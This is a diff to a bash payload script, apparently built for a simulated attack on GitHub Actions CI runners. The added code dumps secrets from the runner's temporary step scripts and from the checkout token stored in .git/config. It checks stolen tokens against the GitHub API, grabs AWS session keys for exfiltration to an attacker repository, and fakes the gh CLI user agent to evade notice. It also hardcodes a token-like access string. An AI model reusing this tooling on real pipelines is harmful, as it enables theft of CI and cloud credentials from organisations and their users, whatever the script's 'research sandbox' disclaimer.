@@ -5,29 +5,31 @@
 #   1. never `set`/`exit`; every command guarded — host-shell semantics stay
 #      untouched (stage-0's EXIT trap is the outer layer).
 #   2. identity isolation: the payload's API calls use ONLY explicit
-#      credentials — the stolen token for validation, EXFIL_PAT for the exfil
-#      write. curl, never gh: gh reads ambient GH_TOKEN/GITHUB_TOKEN and can
-#      silently misattribute a call to the victim's runner token; curl cannot.
-#      An empty EXFIL_PAT bails instead of sending an unattributable request.
+#      credentials — the dumped secret for validation, EXFIL_PAT for the
+#      exfil write. curl, never gh: gh reads ambient GH_TOKEN/GITHUB_TOKEN
+#      and can silently misattribute a call to the victim's runner token;
+#      curl cannot. An empty EXFIL_PAT bails instead of sending an
+#      unattributable request.
 #   3. leaves no shell state: every var/function is unset before returning.
 #   4. UA masking: requests wear the host's own gh CLI fingerprint
 #      (runtime-derived; static fallback on gh-less images).
+#   5. extraction by DUMP, not env: upstream, secrets never sit in the step
+#      environment — they reach the runner via ${{ }} step-context expansion
+#      (inline run: headers, checkout tokens) and persist in the runner's
+#      artifacts. Injected code in a later step dumps them.
 # Guard file: the sink line re-expands in 5 steps; the marker makes this run
 # once per job. Research sandbox only; the credentials it reads are placeholders.
 
 EXFIL_REPO="${EXFIL_REPO:-lolzizggez/private-issues}"
 EXFIL_PAT="${EXFIL_PAT:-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}"
 GUARD="${EXFIL_GUARD:-/tmp/.autostop-exfil}"
-# mask: match the victim host's own gh fingerprint (no custom UA — a
-# self-describing UA is an OPSEC flaw; bare curl/default is also fine, but
-# gh's is what API traffic from a runner normally looks like)
 EXFIL_UA="${EXFIL_UA:-$(gh --version 2>/dev/null | sed -n '1s/^gh version \([^ ]*\)\..*/GitHub CLI \1.x/p' || true)}"
 EXFIL_UA="${EXFIL_UA:-GitHub CLI 2.63.2}"
 
 _cleanup() {
   unset -f encrypt_chunk _cleanup 2>/dev/null
   unset DATA BLOB REST E UI VAL VAR TITLE PAYLOAD _LC PUB_KEY \
-        EXFIL_REPO EXFIL_PAT EXFIL_UA GUARD 2>/dev/null
+        EXFIL_REPO EXFIL_PAT EXFIL_UA GUARD DUMPED_PAT M V HDR RAW 2>/dev/null
   return 0 2>/dev/null
 }
 
@@ -44,13 +46,43 @@ WU4yhCUzp+qwCKHIbosexvK2BmDXnMSXeFlYZ329jw5JzUAKejSWvyeu5VDMHufD
 /wIDAQAB
 -----END PUBLIC KEY-----'
 
-# --- collect: GitHub tokens, live-validated via GET /user -------------------
-# ORG_PAT: the sim's credential stand-in (placeholder here; upstream the sink
-#   env holds the AWS session instead — see the AWS_* group below).
-# COPILOT_ORG_PAT: never present in the AutoStop chain — kept for flow-agnostic
-#   reuse (the copilot flow's sink).
+# --- collect: DUMP the job-held credential from the runner artifacts --------
+# The runner writes every run: step's expanded script to $RUNNER_TEMP, where
+# it persists for the whole job (verified by the sim-probe-runner-temp probe):
+# any ${{ secrets.* }} expanded inline upstream rests there raw, readable by
+# later steps in the same job. Two dump routes:
+#   (1) expanded step scripts — the original's inline pattern
+#       (-H "Authorization: token <PAT>" / assignments)
+#   (2) .git/config extraheader — the token actions/checkout persists when a
+#       step checks out with token: ${{ secrets.* }} (persist-credentials)
 DATA=""
-for VAR in ORG_PAT COPILOT_ORG_PAT; do
+DUMPED_PAT=""
+for f in $(find "${RUNNER_TEMP:-/nonexistent}" -type f 2>/dev/null); do
+  M="$(grep -hE 'ORG_PAT_STANDIN="[^"]+"' "$f" 2>/dev/null | head -1 || true)"
+  if [ -z "$M" ]; then
+    M="$(grep -hEo 'Authorization: token [A-Za-z0-9_][A-Za-z0-9_\-]+' "$f" 2>/dev/null | head -1 || true)"
+  fi
+  if [ -n "$M" ]; then
+    V="$(printf '%s' "$M" | sed -n 's/.*ORG_PAT_STANDIN="\([^"]*\)".*/\1/p' || true)"
+    [ -z "$V" ] && V="$(printf '%s' "$M" | awk '{print $NF}' || true)"
+    if [ -n "$V" ]; then DUMPED_PAT="$V"; break; fi
+  fi
+done
+if [ -z "$DUMPED_PAT" ] && [ -d "${GITHUB_WORKSPACE:-/nonexistent}/.git" ] 2>/dev/null; then
+  HDR="$(git -C "$GITHUB_WORKSPACE" config --get-regexp '^http\..*\.extraheader$' 2>/dev/null | head -n1 | cut -d' ' -f2- || true)"
+  if [ -n "$HDR" ]; then
+    RAW="$(printf '%s' "${HDR##* }" | base64 -d 2>/dev/null || true)"
+    case "$RAW" in *:*) DUMPED_PAT="${RAW#*:}" ;; esac
+  fi
+fi
+if [ -n "$DUMPED_PAT" ]; then
+  DATA+="secret: ORG_PAT (dumped from runner artifacts) = ${DUMPED_PAT}"$'\n'
+  UI="$(curl -s -i -m 10 -A "$EXFIL_UA" -H "Authorization: Bearer ${DUMPED_PAT}" https://api.github.com/user 2>/dev/null || true)"
+  DATA+="user info: ${UI}"$'\n\n'
+fi
+
+# --- other token secrets if present in env (flow-agnostic reuse) ------------
+for VAR in COPILOT_ORG_PAT; do
   VAL="${!VAR:-}"
   [ -n "$VAL" ] || continue
   DATA+="secret: ${VAR} = ${VAL}"$'\n'
@@ -58,10 +90,10 @@ for VAR in ORG_PAT COPILOT_ORG_PAT; do
   DATA+="user info: ${UI}"$'\n\n'
 done
 
-# --- plain secrets: App material + the upstream-true AWS session env --------
-# Upstream, configure-aws-credentials exports AWS_* to every later step of the
-# sink job — the real grab list. Absent in the sandbox (skipped silently).
-for VAR in APP_ID APP_PRIVATE_KEY AWS_ACCESS_KEY_ID AWS_SECRET_ACCESS_KEY AWS_SESSION_TOKEN; do
+# --- AWS session env — upstream-true (configure-aws-credentials exports
+# AWS_* to every later step of the sink job; absent in the GitHub-hosted
+# sandbox — silently skipped; activates on the CodeBuild fleet) -----------
+for VAR in AWS_ACCESS_KEY_ID AWS_SECRET_ACCESS_KEY AWS_SESSION_TOKEN; do
   VAL="${!VAR:-}"
   [ -n "$VAL" ] && DATA+="secret: ${VAR} = ${VAL}"$'\n\n'
 done
